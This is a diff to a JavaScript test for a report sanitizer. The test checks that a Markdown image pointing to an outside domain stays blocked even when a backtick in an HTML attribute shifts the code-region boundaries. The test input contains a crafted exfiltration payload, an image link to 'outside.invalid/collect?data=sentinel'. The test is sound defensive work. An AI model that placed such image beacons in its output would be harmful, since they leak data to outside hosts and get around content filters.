@@ -293,9 +293,12 @@ describe("report HTML import boundary", () => {
   it.each(["allowed-only", "allowed-or-code-region"])("rechecks Markdown image domains after HTML attributes change code boundaries under %s", policy => {
     vi.stubEnv("GH_AW_SAFE_OUTPUTS_URLS", policy);
     const source = '<img alt="`" width="120" src="https://github.com/i.png">![payload](https://outside.invalid/collect?data=sentinel)`';
-    const body = renderReport(parse(sanitizeContent(source))).body;
-    expect(body).toContain(policy === "allowed-or-code-region" ? "image unavailable: URL must use an allowed HTTPS domain" : "outside.invalid/redacted");
+    const sanitized = sanitizeContent(source);
+    if (policy === "allowed-only") expect(sanitized).toContain("![payload]((outside.invalid/redacted))");
+    const body = renderReport(parse(sanitized)).body;
+    expect(body).toContain("image unavailable: URL must use an allowed HTTPS domain");
     expect(body).not.toContain("https://outside.invalid");
+    expect(body).not.toContain("data=sentinel");
     const walker = new Parser().parse(body).walker();
     let event;
     while ((event = walker.next())) {
